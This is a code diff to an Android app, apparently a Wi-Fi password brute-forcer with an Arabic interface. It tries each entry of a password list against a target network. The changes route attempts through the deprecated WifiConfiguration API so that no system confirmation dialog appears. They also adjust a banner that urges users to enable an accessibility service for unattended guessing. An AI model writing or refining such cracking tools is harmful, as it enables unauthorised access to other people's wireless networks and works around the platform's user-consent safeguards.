@@ -293,7 +293,7 @@ public class MainActivity extends android.app.Activity {
         pbLp.rightMargin = dp(16);
         page.addView(progressBar, pbLp);
 
-        // accessibility banner (API 29+ only)
+        // info banner (API 29+ only) — hidden until needed
         if (Build.VERSION.SDK_INT >= 29) {
             accessBanner = new TextView(this);
             accessBanner.setText("⚠ فعّل خدمة الوصول لفحص تلقائي بدون توقف");
@@ -303,13 +303,14 @@ public class MainActivity extends android.app.Activity {
             accessBanner.setPadding(dp(12), dp(8), dp(12), dp(8));
             accessBanner.setClickable(true);
             accessBanner.setOnClickListener(v -> {
-                Intent intent = new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS);
-                startActivity(intent);
+                try {
+                    startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS));
+                } catch (Exception e) {}
             });
             LinearLayout.LayoutParams abLp = matchWrap();
             abLp.topMargin = dp(4);
             page.addView(accessBanner, abLp);
-            if (isAccessServiceOn()) accessBanner.setVisibility(View.GONE);
+            accessBanner.setVisibility(View.GONE); // hidden by default, shown if needed
         }
 
         // password list
@@ -608,6 +609,7 @@ public class MainActivity extends android.app.Activity {
 
         running = true;
         stopRequested = false;
+        legacyBlocked = false; // re-check each run
         currentIndex = 0;
         startTime = System.currentTimeMillis();
         startBtnText.setText("⏹  إيقاف");
@@ -682,19 +684,56 @@ public class MainActivity extends android.app.Activity {
     // ─── WIFI TEST ─────────────────────────────────────────────
 
     private interface PassCB { void onResult(boolean ok); }
+    private interface LegacyCB { void onResult(Boolean ok); } // null = API blocked
+    private boolean legacyBlocked = false;
 
     private void tryPassword(String ssid, String pass, PassCB cb) {
-        if (Build.VERSION.SDK_INT >= 29) tryModern(ssid, pass, cb);
-        else tryLegacy(ssid, pass, cb);
+        if (!legacyBlocked) {
+            // Try legacy first on ALL versions — no dialog if device allows it
+            tryLegacyQuiet(ssid, pass, result -> {
+                if (result != null) { cb.onResult(result); return; }
+                // Legacy API blocked on this device
+                legacyBlocked = true;
+                if (Build.VERSION.SDK_INT >= 29) {
+                    handler.post(() -> {
+                        if (accessBanner != null) {
+                            accessBanner.setText("⚠ اضغط اسم الشبكة في الحوار للفحص");
+                            accessBanner.setVisibility(View.VISIBLE);
+                        }
+                    });
+                    trySpecifier(ssid, pass, cb);
+                } else cb.onResult(false);
+            });
+        } else if (Build.VERSION.SDK_INT >= 29) {
+            trySpecifier(ssid, pass, cb);
+        } else {
+            cb.onResult(false);
+        }
     }
 
-    @SuppressWarnings("NewApi")
-    private void tryModern(String ssid, String pass, PassCB cb) {
-        if (Build.VERSION.SDK_INT < 29) return;
-        trySpecifier(ssid, pass, cb);
+    @SuppressWarnings("deprecation")
+    private void tryLegacyQuiet(String ssid, String pass, LegacyCB cb) {
+        WifiConfiguration cfg = new WifiConfiguration();
+        cfg.SSID = "\"" + ssid + "\"";
+        cfg.preSharedKey = "\"" + pass + "\"";
+        cfg.allowedKeyManagement.set(WifiConfiguration.KeyMgmt.WPA_PSK);
+        int id = wifiManager.addNetwork(cfg);
+        if (id == -1) { cb.onResult(null); return; } // API blocked → null
+        wifiManager.disconnect();
+        if (!wifiManager.enableNetwork(id, true)) {
+            wifiManager.removeNetwork(id);
+            cb.onResult(null); return; // partially blocked
+        }
+        handler.postDelayed(() -> {
+            android.net.wifi.WifiInfo info = wifiManager.getConnectionInfo();
+            boolean ok = info != null && info.getSSID() != null
+                    && info.getSSID().replace("\"", "").equals(ssid) && info.getNetworkId() != -1;
+            wifiManager.removeNetwork(id);
+            wifiManager.reconnect();
+            cb.onResult(ok);
+        }, 2000);
     }
 
-    // Fallback: WifiNetworkSpecifier — shows dialog but reliable, faster timeout
     @SuppressWarnings("NewApi")
     private void trySpecifier(String ssid, String pass, PassCB cb) {
         if (Build.VERSION.SDK_INT < 29) return;
@@ -732,27 +771,7 @@ public class MainActivity extends android.app.Activity {
                 try { connManager.unregisterNetworkCallback(activeCallback); } catch (Exception e) {}
                 activeCallback = null; cb.onResult(false);
             }
-        }, 3000); // 3s instead of 10s
-    }
-
-    @SuppressWarnings("deprecation")
-    private void tryLegacy(String ssid, String pass, PassCB cb) {
-        WifiConfiguration cfg = new WifiConfiguration();
-        cfg.SSID = "\"" + ssid + "\"";
-        cfg.preSharedKey = "\"" + pass + "\"";
-        cfg.allowedKeyManagement.set(WifiConfiguration.KeyMgmt.WPA_PSK);
-        int id = wifiManager.addNetwork(cfg);
-        if (id == -1) { cb.onResult(false); return; }
-        wifiManager.disconnect();
-        if (!wifiManager.enableNetwork(id, true)) { wifiManager.removeNetwork(id); cb.onResult(false); return; }
-        handler.postDelayed(() -> {
-            android.net.wifi.WifiInfo info = wifiManager.getConnectionInfo();
-            boolean ok = info != null && info.getSSID() != null
-                    && info.getSSID().replace("\"", "").equals(ssid) && info.getNetworkId() != -1;
-            wifiManager.removeNetwork(id);
-            wifiManager.reconnect();
-            cb.onResult(ok);
-        }, 2000);
+        }, 3000);
     }
 
     // ─── HELPERS ───────────────────────────────────────────────
